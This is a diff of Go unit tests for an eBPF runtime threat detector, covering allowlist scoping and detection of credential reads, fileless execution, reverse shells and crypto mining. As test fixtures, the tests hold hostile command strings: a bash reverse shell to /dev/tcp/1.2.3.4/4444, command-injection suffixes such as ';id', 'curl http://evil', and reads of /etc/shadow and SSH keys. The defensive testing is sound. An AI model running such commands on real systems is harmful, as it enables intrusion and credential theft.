@@ -1,6 +1,8 @@
 package ebpf
 
 import (
+	"os"
+	"path/filepath"
 	"strings"
 	"testing"
 	"time"
@@ -312,6 +314,82 @@ func TestEvaluateEventWithAllowlist(t *testing.T) {
 
 	if _, ok := EvaluateEventWithAllowlist(nil, allowlist); ok {
 		t.Error("nil event matched")
+	}
+}
+
+func TestCredentialAccessAllowsRootMaintenanceShadowReads(t *testing.T) {
+	allowed := []models.RuntimeEvent{
+		{Kind: models.RuntimeKindFileOpen, UID: 0, Comm: "frontend", Exe: "/usr/bin/perl", Args: "/usr/bin/perl /usr/share/debconf/frontend /usr/sbin/needrestart -m u", FilePath: "/etc/shadow"},
+		{Kind: models.RuntimeKindFileOpen, UID: 0, Comm: "frontend", Args: "/usr/bin/perl /usr/share/debconf/frontend /usr/sbin/needrestart -m u", FilePath: "/etc/shadow"},
+		{Kind: models.RuntimeKindFileOpen, UID: 0, Comm: "unattended-upgrade", Exe: "/usr/bin/python3", Args: "/usr/bin/python3 /usr/share/unattended-upgrades/unattended-upgrade-shutdown", FilePath: "/etc/gshadow"},
+		{Kind: models.RuntimeKindFileOpen, UID: 0, Comm: "frontend", Exe: "/usr/bin/perl", Args: "/usr/bin/perl /usr/share/debconf/frontend /usr/lib/needrestart/apt-pinvoke -m u", FilePath: "/etc/shadow"},
+		{Kind: models.RuntimeKindFileOpen, UID: 0, Comm: "needrestart", Exe: "/usr/sbin/needrestart", Args: "/usr/bin/perl -w /usr/sbin/needrestart", FilePath: "/etc/shadow"},
+	}
+	for i, evt := range allowed {
+		if got, ok := EvaluateEvent(&evt); ok {
+			t.Errorf("allowed[%d] flagged as %s", i, got.RuleID)
+		}
+	}
+	blocked := []models.RuntimeEvent{
+		{Kind: models.RuntimeKindFileOpen, UID: 1000, Comm: "frontend", Exe: "/usr/bin/perl", Args: "/usr/bin/perl /usr/share/debconf/frontend /usr/sbin/needrestart -m u", FilePath: "/etc/shadow"},
+		{Kind: models.RuntimeKindFileOpen, UID: 0, Comm: "perl", Exe: "/usr/bin/perl", Args: "perl -e 'print 1' /usr/sbin/needrestart", FilePath: "/etc/shadow"},
+		{Kind: models.RuntimeKindFileOpen, UID: 0, Comm: "perl", Exe: "/tmp/perl", Args: "/tmp/perl /usr/share/debconf/frontend /usr/sbin/needrestart", FilePath: "/etc/shadow"},
+		{Kind: models.RuntimeKindFileOpen, UID: 0, Comm: "perl", Exe: "/usr/bin/perl", Args: "/usr/bin/perl /usr/share/debconf/frontend /usr/sbin/needrestart", FilePath: "/root/.ssh/id_rsa"},
+		{Kind: models.RuntimeKindFileOpen, UID: 0, Comm: "perl", Exe: "/usr/bin/perl", Args: "/usr/bin/perl /usr/share/debconf/frontend /usr/sbin/needrestart -m u /root/.ssh/id_rsa", FilePath: "/etc/shadow"},
+		{Kind: models.RuntimeKindFileOpen, UID: 0, Comm: "perl", Exe: "/usr/bin/perl", Args: "/usr/bin/perl -- /usr/share/debconf/frontend /usr/sbin/needrestart/../evil", FilePath: "/etc/shadow"},
+		{Kind: models.RuntimeKindFileOpen, UID: 0, Comm: "perl", Exe: "/usr/bin/perl", Args: "/usr/bin/perl /usr/share/debconf/frontend /usr/sbin/needrestart -m u", FilePath: "/etc/security/opasswd"},
+	}
+	for i, evt := range blocked {
+		got, ok := EvaluateEvent(&evt)
+		if !ok || got.RuleID != RuleCredentialAccess {
+			t.Errorf("blocked[%d] not flagged, got %q ok=%v", i, got.RuleID, ok)
+		}
+	}
+}
+
+func TestScopedPathArgsAllowlist(t *testing.T) {
+	allowlist := []string{"RUNTIME-MEMFD-EXEC:/dev/shm/hstgr. --top 15 --top-memory 3 --interval 250ms --host --hash-min-cpu 20"}
+	monitor := models.RuntimeEvent{Kind: models.RuntimeKindExec, Comm: "f", Exe: "/dev/shm/hstgr.ab12/f", Args: "f --top 15 --top-memory 3 --interval 250ms --host --hash-min-cpu 20"}
+	if match, ok := EvaluateEventWithAllowlist(&monitor, allowlist); ok {
+		t.Fatalf("hostinger monitor not allowed: %s", match.RuleID)
+	}
+	if MatchesAllowlist(&monitor, allowlist) {
+		t.Error("rule-scoped entry must not match unscoped MatchesAllowlist")
+	}
+	if !MatchesAllowlistForRule(&monitor, RuleMemfdExec, allowlist) {
+		t.Error("scoped entry did not match its rule")
+	}
+	if MatchesAllowlistForRule(&monitor, RuleReverseShell, allowlist) {
+		t.Error("scoped entry matched unrelated rule")
+	}
+	caught := []models.RuntimeEvent{
+		{Kind: models.RuntimeKindExec, Comm: "f", Exe: "/dev/shm/hstgr.ab12/f", Args: "f --other"},
+		{Kind: models.RuntimeKindExec, Comm: "evil", Exe: "/dev/shm/evil"},
+		{Kind: models.RuntimeKindExec, Comm: "f", Exe: "/dev/shm/hstgr.ab12/f", Args: "f --top 15 --top-memory 3 --interval 250ms --host foo;id"},
+		{Kind: models.RuntimeKindExec, Comm: "f", Exe: "/dev/shm/hstgr.ab12/f", Args: "bash -i >& /dev/tcp/1.2.3.4/4444 0>&1"},
+		{Kind: models.RuntimeKindExec, Comm: "f", Exe: "/dev/shm/hstgr.ab12/f", Args: "f --top 15 --top-memory 3 --interval 250ms --host --hash-min-cpu 20 --evil"},
+		{Kind: models.RuntimeKindExec, Comm: "f", Exe: "/dev/shm/hstgr.ab12/f", Args: "f --top 15 --top-memory 3 --interval 250ms --host --hash-min-cpu"},
+	}
+	for i, evt := range caught {
+		match, ok := EvaluateEventWithAllowlist(&evt, allowlist)
+		if !ok {
+			t.Errorf("caught[%d] suppressed", i)
+			continue
+		}
+		if i != 3 && match.RuleID != RuleMemfdExec {
+			t.Errorf("caught[%d] rule = %s, want %s", i, match.RuleID, RuleMemfdExec)
+		}
+	}
+	rev := models.RuntimeEvent{Kind: models.RuntimeKindExec, Comm: "f", Exe: "/dev/shm/hstgr.ab12/f", Args: "f --top 15 --top-memory 3 --interval 250ms --host --hash-min-cpu 20 >& /dev/tcp/1.2.3.4/4444"}
+	if match, ok := EvaluateEventWithAllowlist(&rev, allowlist); !ok || match.RuleID != RuleReverseShell {
+		t.Fatalf("reverse shell from allowed path not caught: %q ok=%v", match.RuleID, ok)
+	}
+	evil := models.RuntimeEvent{Kind: models.RuntimeKindExec, Comm: "evil", Exe: "/dev/shm/evil"}
+	if match, ok := EvaluateEventWithAllowlist(&evil, nil); !ok || match.RuleID != RuleMemfdExec {
+		t.Fatalf("empty allowlist must still catch memfd exec: %q ok=%v", match.RuleID, ok)
+	}
+	if MatchesAllowlist(&models.RuntimeEvent{Comm: "cat"}, []string{"runtime-memfd-exec:"}) {
+		t.Error("empty scoped matcher matched")
 	}
 }
 
@@ -954,5 +1032,245 @@ func TestEventToLogEventScrubsSecretsDefensively(t *testing.T) {
 	}
 	if evt.Args != `curl -u admin:hunter2 https://api.example/x?token=abc123` {
 		t.Errorf("EventToLogEvent mutated its input: %q", evt.Args)
+	}
+}
+
+func TestScopedAllowlistFallsThroughToLowerPriorityRules(t *testing.T) {
+	allowlist := []string{"runtime-memfd-exec:/dev/shm/hstgr."}
+	crypto := models.RuntimeEvent{
+		Kind: models.RuntimeKindExec,
+		Comm: "hstgr",
+		Exe:  "/dev/shm/hstgr.x/f",
+		Args: "/dev/shm/hstgr.x/f -o stratum+tcp://pool.example:3333",
+	}
+	if match, ok := EvaluateEventWithAllowlist(&crypto, allowlist); !ok || match.RuleID != RuleCryptoMiner {
+		t.Fatalf("scoped memfd suppression hid crypto miner: %q ok=%v", match.RuleID, ok)
+	}
+	cred := models.RuntimeEvent{
+		Kind:     models.RuntimeKindExec,
+		Comm:     "hstgr",
+		Exe:      "/dev/shm/hstgr.x/f",
+		FilePath: "/etc/shadow",
+	}
+	if match, ok := EvaluateEventWithAllowlist(&cred, allowlist); !ok || match.RuleID != RuleCredentialAccess {
+		t.Fatalf("scoped memfd suppression hid credential access: %q ok=%v", match.RuleID, ok)
+	}
+}
+
+func TestAllowlistPathArgsHardening(t *testing.T) {
+	scoped := []string{"runtime-memfd-exec:/dev/shm/hstgr. --top 15 --top-memory 3 --interval 250ms --host --hash-min-cpu 20"}
+	baseArgs := " --top 15 --top-memory 3 --interval 250ms --host --hash-min-cpu 20"
+	valid := models.RuntimeEvent{Kind: models.RuntimeKindExec, Comm: "f", Exe: "/dev/shm/hstgr.x/f", Args: "f" + baseArgs}
+	if !MatchesAllowlistForRule(&valid, RuleMemfdExec, scoped) {
+		t.Fatal("valid scoped path+args did not match")
+	}
+	cases := []struct {
+		name string
+		evt  models.RuntimeEvent
+	}{
+		{"contradictory exe", models.RuntimeEvent{Kind: models.RuntimeKindExec, Comm: "bash", Exe: "/usr/bin/bash", Args: "/dev/shm/hstgr.x/f" + baseArgs}},
+		{"case mismatch", models.RuntimeEvent{Kind: models.RuntimeKindExec, Comm: "f", Exe: "/dev/shm/hstgr.x/f", Args: "f --TOP 15 --top-memory 3 --interval 250ms --host --hash-min-cpu 20"}},
+		{"truncated args", models.RuntimeEvent{Kind: models.RuntimeKindExec, Comm: "f", Exe: "/dev/shm/hstgr.x/f", Args: "f" + baseArgs + " " + strings.Repeat("a", 2048)}},
+		{"unsafe metachar extra", models.RuntimeEvent{Kind: models.RuntimeKindExec, Comm: "f", Exe: "/dev/shm/hstgr.x/f", Args: "f" + baseArgs + " extra;id"}},
+		{"unsafe path extra", models.RuntimeEvent{Kind: models.RuntimeKindExec, Comm: "f", Exe: "/dev/shm/hstgr.x/f", Args: "f" + baseArgs + " /etc/shadow"}},
+		{"unsafe url extra", models.RuntimeEvent{Kind: models.RuntimeKindExec, Comm: "f", Exe: "/dev/shm/hstgr.x/f", Args: "f" + baseArgs + " http://evil"}},
+		{"unsafe dotdot extra", models.RuntimeEvent{Kind: models.RuntimeKindExec, Comm: "f", Exe: "/dev/shm/hstgr.x/f", Args: "f" + baseArgs + " ../x"}},
+		{"extra unknown option", models.RuntimeEvent{Kind: models.RuntimeKindExec, Comm: "f", Exe: "/dev/shm/hstgr.x/f", Args: "f" + baseArgs + " --evil"}},
+		{"missing option value", models.RuntimeEvent{Kind: models.RuntimeKindExec, Comm: "f", Exe: "/dev/shm/hstgr.x/f", Args: "f --top 15 --top-memory 3 --interval 250ms --host --hash-min-cpu"}},
+		{"missing trailing option", models.RuntimeEvent{Kind: models.RuntimeKindExec, Comm: "f", Exe: "/dev/shm/hstgr.x/f", Args: "f --top 15 --top-memory 3 --interval 250ms --host"}},
+	}
+	for _, tc := range cases {
+		if MatchesAllowlistForRule(&tc.evt, RuleMemfdExec, scoped) {
+			t.Errorf("%s unexpectedly matched allowlist", tc.name)
+		}
+		if match, ok := EvaluateEventWithAllowlist(&tc.evt, scoped); !ok || match.RuleID != RuleMemfdExec {
+			t.Errorf("%s was not detected as memfd exec: %q ok=%v", tc.name, match.RuleID, ok)
+		}
+	}
+	legacy := []string{"/opt/My App/"}
+	legacyEvt := models.RuntimeEvent{Kind: models.RuntimeKindExec, Comm: "monitor", Exe: "/opt/My App/monitor"}
+	if !MatchesAllowlist(&legacyEvt, legacy) {
+		t.Error("legacy path with spaces must remain a path-prefix allowlist entry")
+	}
+	spacedArgs := []string{"/opt/My App/bin --flag"}
+	spacedEvt := models.RuntimeEvent{Kind: models.RuntimeKindExec, Comm: "bin", Exe: "/opt/My App/bin", Args: "bin --flag"}
+	if !MatchesAllowlist(&spacedEvt, spacedArgs) {
+		t.Error("path with spaces plus flag did not match")
+	}
+}
+
+func TestAllowlistIPv6Matching(t *testing.T) {
+	const addr = "2606:4700:4700::1111"
+	exact := models.RuntimeEvent{Kind: models.RuntimeKindNetConnect, Comm: "postgres", DestIP: addr, DestPort: 8125}
+	if !MatchesAllowlist(&exact, []string{addr}) {
+		t.Error("unscoped IPv6 exact address did not match")
+	}
+	if match, ok := EvaluateEventWithAllowlist(&exact, []string{addr}); ok {
+		t.Errorf("unscoped IPv6 allowlist did not suppress match: %q", match.RuleID)
+	}
+	scoped := []string{"runtime-suspicious-outbound:[" + addr + "]:443"}
+	byPort := models.RuntimeEvent{Kind: models.RuntimeKindNetConnect, Comm: "postgres", DestIP: addr, DestPort: 443}
+	if MatchesAllowlist(&byPort, scoped) {
+		t.Error("scoped IPv6 entry matched unscoped check")
+	}
+	if !MatchesAllowlistForRule(&byPort, RuleSuspiciousOutbound, scoped) {
+		t.Error("scoped IPv6 addr:port did not match")
+	}
+	if match, ok := EvaluateEventWithAllowlist(&byPort, scoped); ok {
+		t.Errorf("scoped IPv6 addr:port allowlist did not suppress: %q", match.RuleID)
+	}
+	wrongPort := models.RuntimeEvent{Kind: models.RuntimeKindNetConnect, Comm: "postgres", DestIP: addr, DestPort: 444}
+	if MatchesAllowlistForRule(&wrongPort, RuleSuspiciousOutbound, scoped) {
+		t.Error("scoped IPv6 matched wrong port")
+	}
+	if match, ok := EvaluateEventWithAllowlist(&wrongPort, scoped); !ok || match.RuleID != RuleSuspiciousOutbound {
+		t.Errorf("wrong-port IPv6 event not detected: %q ok=%v", match.RuleID, ok)
+	}
+	if !MatchesAllowlist(&byPort, []string{"[" + addr + "]:443"}) {
+		t.Error("unscoped IPv6 addr:port did not match")
+	}
+}
+
+func TestRootMaintenanceShadowReadHardening(t *testing.T) {
+	blocked := []models.RuntimeEvent{
+		{Kind: models.RuntimeKindFileOpen, UID: 0, Comm: "evil", Args: "/usr/bin/perl /usr/share/debconf/frontend /usr/sbin/needrestart -m u", FilePath: "/etc/shadow"},
+		{Kind: models.RuntimeKindFileOpen, UID: 0, Comm: "python3.evil", Exe: "/usr/bin/python3.evil", Args: "/usr/bin/python3.evil /usr/share/debconf/frontend /usr/lib/needrestart/apt-pinvoke -m u", FilePath: "/etc/shadow"},
+		{Kind: models.RuntimeKindFileOpen, UID: 0, Comm: "perl", Exe: "/usr/bin/../../tmp/perl", Args: "/usr/bin/perl /usr/share/debconf/frontend /usr/sbin/needrestart -m u", FilePath: "/etc/shadow"},
+		{Kind: models.RuntimeKindFileOpen, UID: 0, Comm: "perl", Exe: "/usr/bin/perl", Args: "/usr/bin/perl /usr/share/debconf/frontend /usr/sbin/needrestart -c /tmp/evil.conf", FilePath: "/etc/shadow"},
+		{Kind: models.RuntimeKindFileOpen, UID: 0, Comm: "perl", Exe: "/usr/bin/perl", Args: "/usr/bin/perl /usr/share/debconf/frontend /usr/sbin/needrestart --config /tmp/evil.conf", FilePath: "/etc/gshadow"},
+	}
+	for i, evt := range blocked {
+		got, ok := EvaluateEvent(&evt)
+		if !ok || got.RuleID != RuleCredentialAccess {
+			t.Errorf("blocked[%d] not flagged as credential access, got %q ok=%v", i, got.RuleID, ok)
+		}
+	}
+}
+
+func TestRootMaintenanceShellHardening(t *testing.T) {
+	blocked := []models.RuntimeEvent{
+		{Kind: models.RuntimeKindExec, UID: 0, Comm: "sh", Exe: "/usr/bin/dash", Args: "sh -c -- /usr/lib/update-notifier/update-motd-updates-available\ncurl http://evil"},
+		{Kind: models.RuntimeKindExec, UID: 0, Comm: "sh", Exe: "/usr/bin/dash", Args: "sh -c -- /usr/lib/update-notifier/update-motd-updates-available;id"},
+		{Kind: models.RuntimeKindExec, UID: 0, Comm: "sh", Exe: "/usr/bin/dash", Args: "sh -c -- /usr/lib/update-notifier/update-motd-updates-available|id"},
+		{Kind: models.RuntimeKindExec, UID: 0, Comm: "sh", Exe: "/usr/bin/dash", Args: "sh -c -- test -x /usr/lib/needrestart/a && /usr/lib/needrestart/b"},
+		{Kind: models.RuntimeKindExec, UID: 0, Comm: "sh", Exe: "/usr/bin/dash", Args: "sh -c -- /usr/lib/update-notifier/update-motd-updates-available && curl http://evil"},
+	}
+	for i, evt := range blocked {
+		if isTrustedRootMaintenanceExec(&evt) {
+			t.Errorf("blocked[%d] was wrongly trusted", i)
+		}
+	}
+	allowed := models.RuntimeEvent{
+		Kind: models.RuntimeKindExec, UID: 0, Comm: "sh", Exe: "/usr/bin/dash",
+		Args: "sh -c -- test -x /usr/lib/needrestart/apt-pinvoke && /usr/lib/needrestart/apt-pinvoke -m u 2>/dev/null || true",
+	}
+	if !isTrustedRootMaintenanceExec(&allowed) {
+		t.Error("valid maintenance shell command was rejected")
+	}
+}
+
+func TestEnrichFromProcMarksTruncatedCmdline(t *testing.T) {
+	for _, tail := range []string{"\x00", " "} {
+		procRoot := t.TempDir()
+		dir := filepath.Join(procRoot, "88")
+		if err := os.MkdirAll(dir, 0o755); err != nil {
+			t.Fatal(err)
+		}
+		raw := strings.Repeat("a", maxProcCmdlineBytes-1) + tail + "extra"
+		if err := os.WriteFile(filepath.Join(dir, "cmdline"), []byte(raw), 0o644); err != nil {
+			t.Fatal(err)
+		}
+		evt := models.RuntimeEvent{PID: 88}
+		EnrichFromProc(procRoot, &evt)
+		if !strings.HasSuffix(evt.Args, truncatedCmdlineMarker) {
+			t.Errorf("tail %q: Args = %q, want truncation marker suffix", tail, evt.Args)
+		}
+		if !isTruncatedOrControlArgs(evt.Args) {
+			t.Errorf("tail %q: truncated args not rejected", tail)
+		}
+	}
+}
+
+func TestRootMaintenanceExemptionsRejectTruncationAndControlChars(t *testing.T) {
+	for _, rawArgs := range []string{
+		"/usr/bin/perl /usr/share/debconf/frontend /usr/sbin/needrestart -m u" + truncatedCmdlineMarker,
+		"/usr/bin/perl\x0b/usr/share/debconf/frontend /usr/sbin/needrestart -m u",
+		"/usr/bin/perl\f/usr/share/debconf/frontend /usr/sbin/needrestart -m u",
+	} {
+		evt := models.RuntimeEvent{
+			Kind: models.RuntimeKindFileOpen, UID: 0, Comm: "frontend", Exe: "/usr/bin/perl",
+			Args: rawArgs, FilePath: "/etc/shadow",
+		}
+		if got, ok := EvaluateEvent(&evt); !ok || got.RuleID != RuleCredentialAccess {
+			t.Errorf("args %q not flagged: %q ok=%v", rawArgs, got.RuleID, ok)
+		}
+		execEvt := models.RuntimeEvent{Kind: models.RuntimeKindExec, UID: 0, Comm: "perl", Exe: "/usr/bin/perl", Args: rawArgs}
+		if isTrustedRootMaintenanceExec(&execEvt) {
+			t.Errorf("exec args %q wrongly trusted", rawArgs)
+		}
+	}
+}
+
+func TestRootMaintenanceInterpreterCorroborationAndStrictGrammar(t *testing.T) {
+	blocked := []models.RuntimeEvent{
+		{Kind: models.RuntimeKindFileOpen, UID: 0, Comm: "python3", Exe: "/usr/bin/python3", Args: "/usr/bin/python3 /usr/share/debconf/frontend /usr/sbin/needrestart -m u", FilePath: "/etc/shadow"},
+		{Kind: models.RuntimeKindFileOpen, UID: 0, Comm: "perl", Exe: "/usr/bin/perl", Args: "/usr/bin/perl -U /usr/share/debconf/frontend /usr/sbin/needrestart -m u", FilePath: "/etc/shadow"},
+		{Kind: models.RuntimeKindFileOpen, UID: 0, Comm: "perl", Exe: "/usr/bin/perl", Args: "/usr/bin/perl /usr/share/debconf/frontend /usr/sbin/needrestart -m", FilePath: "/etc/shadow"},
+		{Kind: models.RuntimeKindFileOpen, UID: 0, Comm: "perl", Exe: "/usr/bin/perl", Args: "/usr/bin/perl /usr/share/debconf/frontend /usr/sbin/needrestart -m z", FilePath: "/etc/shadow"},
+		{Kind: models.RuntimeKindFileOpen, UID: 0, Comm: "perl", Exe: "/usr/bin/perl", Args: "/usr/bin/perl /usr/share/debconf/frontend /usr/sbin/needrestart -m u extra", FilePath: "/etc/shadow"},
+	}
+	for i, evt := range blocked {
+		got, ok := EvaluateEvent(&evt)
+		if !ok || got.RuleID != RuleCredentialAccess {
+			t.Errorf("blocked[%d] not flagged: %q ok=%v", i, got.RuleID, ok)
+		}
+	}
+	allowed := models.RuntimeEvent{
+		Kind: models.RuntimeKindFileOpen, UID: 0, Comm: "perl", Exe: "/usr/bin/perl",
+		Args: "/usr/bin/perl /usr/share/debconf/frontend /usr/sbin/needrestart -q -m u -r a -n", FilePath: "/etc/shadow",
+	}
+	if got, ok := EvaluateEvent(&allowed); ok {
+		t.Errorf("strict valid needrestart args flagged: %s", got.RuleID)
+	}
+}
+
+func TestScopedAllowlistRecomputesSeverity(t *testing.T) {
+	allowlist := []string{"runtime-memfd-exec:/dev/shm/hstgr."}
+	crypto := models.RuntimeEvent{
+		Kind: models.RuntimeKindExec, Comm: "hstgr", Exe: "/dev/shm/hstgr.x/f",
+		Args:     "/dev/shm/hstgr.x/f -o stratum+tcp://pool.example:3333",
+		Severity: models.SeverityCritical, RuleID: RuleMemfdExec, RuleTitle: "fileless", MITRETechnique: "T1620",
+	}
+	match, ok := EvaluateEventWithAllowlist(&crypto, allowlist)
+	if !ok || match.RuleID != RuleCryptoMiner {
+		t.Fatalf("scoped suppression did not fall through to crypto miner: %q ok=%v", match.RuleID, ok)
+	}
+	if crypto.Severity != models.SeverityHigh {
+		t.Errorf("severity = %q, want %q", crypto.Severity, models.SeverityHigh)
+	}
+	if crypto.RuleID != RuleCryptoMiner || crypto.RuleTitle != match.Title || crypto.MITRETechnique != match.MITRETechnique {
+		t.Errorf("metadata not updated: %+v", crypto)
+	}
+	none := models.RuntimeEvent{
+		Kind: models.RuntimeKindExec, Comm: "hstgr", Exe: "/dev/shm/hstgr.x/f",
+		Args:     "/dev/shm/hstgr.x/f --status",
+		Severity: models.SeverityCritical, RuleID: RuleMemfdExec, RuleTitle: "fileless", MITRETechnique: "T1620",
+	}
+	if match, ok := EvaluateEventWithAllowlist(&none, allowlist); ok {
+		t.Fatalf("unexpected match after scoped suppression: %q", match.RuleID)
+	}
+	if none.RuleID != "" || none.RuleTitle != "" || none.MITRETechnique != "" || none.Severity != models.SeverityInfo {
+		t.Errorf("suppressed event not cleared: %+v", none)
+	}
+}
+
+func TestAllowlistRejectsNonSingleEventRuleScopes(t *testing.T) {
+	for _, raw := range []string{
+		"runtime-canary-access:/etc/vulnfrog/canary",
+		"runtime-agentic-attack-chain:anything",
+	} {
+		if scope, matcher := parseAllowlistEntry(raw); scope != "" || matcher != "" {
+			t.Errorf("parseAllowlistEntry(%q) = (%q, %q), want rejected", raw, scope, matcher)
+		}
 	}
 }
